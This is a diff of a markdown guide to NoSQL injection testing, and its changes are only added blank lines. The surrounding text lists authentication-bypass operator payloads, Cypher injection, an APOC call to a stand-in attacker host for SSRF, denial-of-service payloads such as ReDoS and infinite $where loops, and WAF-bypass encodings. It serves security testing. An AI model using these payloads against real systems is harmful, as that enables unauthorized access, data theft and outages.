@@ -10,12 +10,14 @@ NoSQL injection exploits the mismatch between how applications pass user input t
 ## Attack Surface
 
 **Input shapes that reach query filters**
+
 - JSON body parameters parsed straight into query objects
 - Form fields with bracket notation (`field[$ne]=`) coerced into operator objects by Express, PHP, and similar middleware
 - URL-encoded JSON in query strings, headers, and cookies
 - GraphQL variables passed directly into resolver-level NoSQL filters
 
 **Code patterns that enable injection**
+
 - Raw filter dicts/objects from user input handed to `find`/`findOne`/`aggregate`
 - String concatenation into Cypher / CQL / Redis commands instead of the driver's parameterized form
 - ODM passthrough: Mongoose `{strict: false}`, Morphia raw `where()`, PyMongo `find()` with unsanitized JSON dicts (legacy `eval()` is fatal)
@@ -53,6 +55,7 @@ Test whether operators pass through to the database:
 ```json
 {"username": {"$gt": ""}, "password": {"$gt": ""}}
 ```
+
 If authentication succeeds or response differs, operator injection is confirmed.
 
 ## Key Vulnerabilities
@@ -185,6 +188,7 @@ session.run(f"MATCH (u:User {{name: '{name}'}}) RETURN u")
 ```
 
 **APOC abuse** (when `apoc.*` procedures are enabled via `dbms.security.procedures.unrestricted`):
+
 - `CALL apoc.load.json('http://attacker/x')` — SSRF and external data fetch
 - `CALL apoc.cypher.run("...", {})` — dynamic query execution from a string
 - `CALL dbms.security.listUsers()` — user enumeration on misconfigured Community Edition
@@ -211,6 +215,7 @@ db.adminCommand({getParameter: 1, javascriptEnabled: 1})
 ```
 
 DoS surface (use only with explicit authorization scope):
+
 - **ReDoS**: `{"field": {"$regex": "^(a+)+$"}}` against long values triggers catastrophic backtracking
 - **Large `$in` arrays**: thousands of values force linear scans on unindexed fields
 - **Infinite `$where` loops**: `{"$where": "while(true){}"}` if SSJS is enabled without query timeouts
@@ -219,14 +224,17 @@ DoS surface (use only with explicit authorization scope):
 ## Bypass Techniques
 
 **Type Coercion**
+
 - Send operators as arrays: `{"$gt": [""]}` — some drivers coerce arrays
 - Mix string and object types in the same request to trigger parser branches
 
 **Encoding**
+
 - URL-encode brackets: `username%5B%24ne%5D=x` → `username[$ne]=x`
 - Double-encode for WAFs sitting in front of JSON-parsing backends
 
 **Operator Alternatives**
+
 - `$nin` (not in), `$exists: false`, `$type` — alternative operators that reach the same result when `$ne` is filtered
 - `$not` wrapping another operator: `{"field": {"$not": {"$eq": "value"}}}`
 - `$expr` with `$ne` for complex comparisons: `{"$expr": {"$ne": ["$password", "wrong"]}}`
